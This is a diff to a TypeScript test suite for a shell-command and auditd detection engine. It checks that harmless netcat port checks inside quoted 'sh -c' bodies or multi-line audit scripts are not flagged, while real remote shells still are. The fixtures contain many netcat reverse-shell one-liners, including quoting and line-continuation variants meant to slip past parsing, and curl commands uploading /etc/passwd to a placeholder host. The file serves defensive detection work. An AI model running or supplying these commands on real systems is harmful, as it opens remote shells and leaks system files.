@@ -100,16 +100,131 @@ describe("an option of a later command is not an option of nc", () => {
     expect(judgePayload(command).reverseShell).toBe(false);
   });
 
-  // Known limits. A closing quote that does not follow the program name pairs with the next one, and an
-  // audit argument loses its line breaks before it is graded.
-  it("still reads past the end of a quoted command", () => {
-    expect(shellHistoryGrade('sh -c "nc -zv db01 22" && echo -e "ok"').severity).toBe("High");
-    expect(audit("nc -zv db01 22\necho -e ok").mitreTechniques).toContain("T1571");
-  });
-
   // The known limit: a bare `;` also stands inside an unquoted value (`;type=`), so it is read over.
   it("still reads over a `;` with no space on either side", () => {
     expect(shellHistoryGrade("nc -zv db01 22;echo -e ok").severity).toBe("High");
+  });
+});
+
+// A quoted shell body and a script of several lines in one audit row (#4288).
+const SHELL = `nc ${P} 4444 -e /bin/sh`;
+
+describe("a port check inside a quoted shell command is not a remote shell", () => {
+  it.each([
+    'sh -c "nc -zv db01 22" && echo -e "ok"',
+    "sh -c 'nc -zv db01 22' && echo -e 'ok'",
+    'sh -c "nc -zv db01 22"; echo -e "ok"',
+    'sh -c "nc -zv db01 22" >/dev/null 2>&1 && echo -e ok "x"',
+    '(sh -c "nc -zv db01 22") || echo -e "no"',
+    'timeout 2 bash -c "nc -zv db01 22" || echo -e "down"',
+    'sh -lc "nc -zv db01 22" | grep -e "open"',
+    'sh -c "nc -zv db01 22" && echo -e "start /bin/sh"',
+    'sh -c "nc -zv \\"$H\\" $(cat port)" && echo -e "ok"',
+  ])("%s", (command) => {
+    expect(shellHistoryGrade(command).severity).toBe("Info");
+    expect(osquery(command).severity).toBe("Info");
+    expect(audit(command).mitreTechniques ?? []).not.toContain("T1571");
+    expect(tradecraftSignal("", command)).toBeNull();
+    expect(judgePayload(command).reverseShell).toBe(false);
+  });
+
+  it("does not read a later command's option as an upload", () => {
+    expect(isUpload(`sh -c "curl -s ${U}" | grep -F "a=1"`)).toBe(false);
+  });
+
+  it.each([`sh -c 'curl -T /tmp/a ${U}'`, `bash -c "curl -F f=@/etc/passwd ${U}" && echo "ok"`])(
+    "keeps an upload inside the body: %s",
+    (command) => {
+      expect(isUpload(command)).toBe(true);
+    },
+  );
+});
+
+describe("a real shell in or around a quoted command stays one", () => {
+  it.each([
+    `sh -c "${SHELL}"`,
+    `sh -c "${SHELL}" && echo -e "ok"`,
+    `bash -c 'nc -e /bin/bash ${P} 4444; sleep 1'`,
+    `sh -c "rm f; ${SHELL}" && echo -e "ok"`,
+    `sh -c "nc \\"$H\\" 4444 -e /bin/sh"`,
+    `sh -c "nc "$H" 4444 -e /bin/sh"`,
+    `sh -c 'nc '\\''${P}'\\'' 4444 -e /bin/sh'`,
+    `sh -c 'nc '"$H"' 4444 -e /bin/sh'`,
+    `sh -c "nc $(cat /tmp/h | tr -d " ") 4444 -e /bin/sh"`,
+    `sh -c 'nc "$@"' x ${P} 4444 -e /bin/sh`,
+    `sh -c "nc $1 $2" x ${P} 4444 -e /bin/sh`,
+    `sh -c 'nc ${P} 4444' -e /bin/sh`,
+    `sh -c 'nc' ${P} 4444 -e /bin/sh`,
+    `sh -c "/tmp/nc" ${P} 4444 -e /bin/sh`,
+    `echo don't; sh -c '${SHELL}'`,
+    `echo "abc; sh -c "${SHELL}"`,
+    `sh -c "echo don't; ${SHELL}"`,
+    `sh -c 'echo "abc; ${SHELL}' && echo -e ok`,
+    `grep "sh -c " x.log; nc "${P}" 4444 -e /bin/sh`,
+    `grep "sh -c " x.log; nc ${P} 4444 -e "/bin/sh"`,
+    `x="; ${SHELL}`,
+    `sh -c "nc ${P} 4444 \\\n-e /bin/sh"`,
+    `sh -a -b -c "${SHELL}"`,
+  ])("%s", (command) => {
+    expect(shellHistoryGrade(command).severity).toBe("High");
+    expect(judgePayload(command).reverseShell).toBe(true);
+  });
+});
+
+/** A `sh -c` script written as hex, as an EXECVE argument or as the process title. */
+function auditScript(script: string, form: "EXECVE" | "PROCTITLE") {
+  const hex = (text: string) => Buffer.from(text).toString("hex").toUpperCase();
+  const stamp = "msg=audit(1490451217.272:270):";
+  const record =
+    form === "EXECVE"
+      ? `type=EXECVE ${stamp} argc=3 a0="sh" a1="-c" a2=${hex(script)}`
+      : `type=PROCTITLE ${stamp} proctitle=${hex(`sh\0-c\0${script}`)}`;
+  return parseAuditdLog(record).events[0];
+}
+
+describe.each(["EXECVE", "PROCTITLE"] as const)("a script of several lines in one audit %s", (form) => {
+  const run = (script: string) => auditScript(script, form);
+
+  it.each([
+    "nc -z db01 5432\necho -e ok",
+    "nc -z db01 5432\r\necho -e ok",
+    "#!/bin/sh\necho don't\nnc -z db01 5432\necho -e ok",
+    'nc -z db01 5432\necho -e "ok"',
+  ])("is no remote shell for a port check: %j", (script) => {
+    expect(run(script).mitreTechniques ?? []).not.toContain("T1571");
+  });
+
+  it("is no remote shell for a quoted port check", () => {
+    const event = run('sh -c "nc -zv db01 22" && echo -e "ok"');
+    expect(event.mitreTechniques ?? []).not.toContain("T1571");
+  });
+
+  it.each([
+    `${SHELL}\necho done`,
+    `cd /tmp\n${SHELL}\necho done`,
+    `cd /tmp\nexec ${SHELL}`,
+    `echo don't\n${SHELL}`,
+    `echo "abc\n${SHELL}`,
+    `nc -z db01 22\n${SHELL}`,
+    `nc ${P} 4444 \\\n-e /bin/sh`,
+    `nc ${P} 4444 \\\r\n-e /bin/sh`,
+    `cd /tmp\r\nnc ${P} \\\r\n4444 \\\r\n-e /bin/sh\r\necho done`,
+  ])("keeps a real remote shell: %j", (script) => {
+    const event = run(script);
+    expect(event.mitreTechniques).toContain("T1571");
+    expect(event.severity).toBe("Medium");
+  });
+
+  it("keeps the row text on one line and counts it with the same command written with spaces", () => {
+    const script = "nc -z db01 5432\necho -e ok";
+    const spaced = "nc -z db01 5432 echo -e ok";
+    expect(run(script).description).toBe(run(spaced).description);
+    expect(run(script).description).toContain("cmd=sh -c nc -z db01 5432 echo -e ok");
+    expect(run(script).description).not.toContain("\n");
+    const record = (serial: number, text: string) =>
+      `type=EXECVE msg=audit(1490451217.272:${serial}): argc=3 a0="sh" a1="-c" a2=${Buffer.from(text).toString("hex")}`;
+    const rows = parseAuditdLog([record(1, script), record(2, spaced)].join("\n")).events;
+    expect(rows.map((e) => e.count)).toEqual([2]);
   });
 });
 
@@ -244,6 +359,17 @@ describe("a long line is read in linear time", () => {
     "; a=b ",
     "; a=b.c.d",
     ";          ",
+    " -sh",
+    "bash -bash ",
+    "sh -c ",
+    'sh -c "',
+    "sh -c '",
+    'sh -c "$(',
+    'sh -c "$(sh -c ")',
+    'sh -c "`sh -c "`',
+    'sh -c "\\" ',
+    'sh -c "nc x" ; ',
+    "sh -c 'x' nc ",
   ])("%j", (part) => {
     const line = long(part);
     const started = performance.now();
@@ -263,4 +389,11 @@ describe("a long line is read in linear time", () => {
     audit(line);
     expect(performance.now() - started).toBeLessThan(5000);
   });
+});
+
+it("reads a long quoted body", () => {
+  const body = `sh -c "${long('a \\" $b $(c) `d` ')}"; echo -e x`;
+  const started = performance.now();
+  expect(shellHistoryGrade(`nc -z h 22; ${body}`).severity).toBeDefined();
+  expect(performance.now() - started).toBeLessThan(5000);
 });
